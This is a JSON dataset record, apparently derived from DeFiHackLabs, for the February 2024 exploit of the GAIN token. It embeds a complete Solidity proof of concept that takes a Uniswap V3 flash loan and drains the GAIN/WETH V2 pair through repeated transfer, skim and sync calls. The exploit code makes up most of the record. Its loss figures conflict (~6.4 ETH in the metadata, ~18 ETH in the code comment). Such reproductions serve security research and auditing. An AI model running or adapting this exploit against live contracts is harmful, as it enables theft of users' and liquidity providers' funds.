@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240221_gain",
+  "slug": "gain_badfunctionimpl",
+  "vuln_type": "bad function implementation",
+  "protocol_name": "GAIN",
+  "attack_date": "2024-02-21",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "GAIN - bad function implementation - Lost: ~6.4 ETH - Lost: ~6.4 ETH",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~18ETH\n// Attacker : https://etherscan.io/address/0x0000000f95c09138dfea7d9bcf3478fc2e13dcab\n// Attack Contract : https://etherscan.io/address/0x9a4b9fd32054bfe2099f2a0db24932a4d5f38d0f\n// Created Attack Contract: https://etherscan.io/address/0x9A4B9FD32054bFE2099F2a0dB24932A4d5F38D0F\n// Attack Tx : https://etherscan.io/tx/0x7acc896b8d82874c67127ff3359d7437a15fdb4229ed83da00da1f4d8370764e\n\n// @Analysis\n \n\ncontract ContractTest is Test {\n    IWETH WETH = IWETH(payable(address(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2)));\n    IERC20 GAIN = IERC20(0xdE59b88abEFA5e6C8aA6D742EeE0f887Dab136ac);\n    Uni_Pair_V3 univ3USDT = Uni_Pair_V3(0xc7bBeC68d12a0d1830360F8Ec58fA599bA1b0e9b);\n    Uni_Pair_V2 univ2GAIN = Uni_Pair_V2(0x31d80EA33271891986D873B397d849A92EF49255);\n    address[] private addrPath = new address[](2);\n    uint256 totalBorrowed = 0.1 ether;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 19_277_620 - 1);\n        vm.label(address(WETH), \"WETH\");\n        vm.label(address(univ3USDT), \"Uniswap V3: USDT\");\n        vm.label(address(univ2GAIN), \"Uniswap V2: GAIN\");\n        approveAll();\n    }\n\n    function testExploit() external {\n        address[] memory tokens = new address[](1);\n        tokens[0] = address(WETH);\n        uint256[] memory amounts = new uint256[](1);\n        amounts[0] = totalBorrowed;\n        bytes memory userData = \"\";\n        console.log(\"Before Start: %d ETH\", WETH.balanceOf(address(this)));\n        univ3USDT.flash(address(this), totalBorrowed, 0, userData);\n        uint256 intRes = WETH.balanceOf(address(this)) / 1 ether;\n        uint256 decRes = WETH.balanceOf(address(this)) - intRes * 1e18;\n        console.log(\"Attack Exploit: %s.%s ETH\", intRes, decRes);\n    }\n\n    function uniswapV3FlashCallback(uint256 fee0, uint256 fee1, bytes memory data) external {\n        WETH.transfer(address(univ2GAIN), totalBorrowed);\n        exploitGAIN();\n        WETH.transfer(address(univ3USDT), totalBorrowed + fee0);\n    }\n\n    function exploitGAIN() internal {\n        uint256 amount = 100_000;\n        univ2GAIN.swap(0, amount, address(this), \"\");\n        GAIN.transfer(address(univ2GAIN), 100);\n        univ2GAIN.skim(address(this));\n        univ2GAIN.sync();\n        GAIN.transfer(address(univ2GAIN), 188);\n        univ2GAIN.skim(address(this));\n        univ2GAIN.sync();\n        GAIN.transfer(address(univ2GAIN), 130_000_000_000_000);\n        uint256 leave_dust = WETH.balanceOf(address(univ2GAIN)) - WETH.balanceOf(address(univ2GAIN)) / 100;\n        univ2GAIN.swap(leave_dust, 0, address(this), \"\");\n    }\n\n    function approveAll() internal {\n        WETH.approve(address(this), type(uint256).max);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-02/GAIN_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~6.4 ETH"
+  }
+}
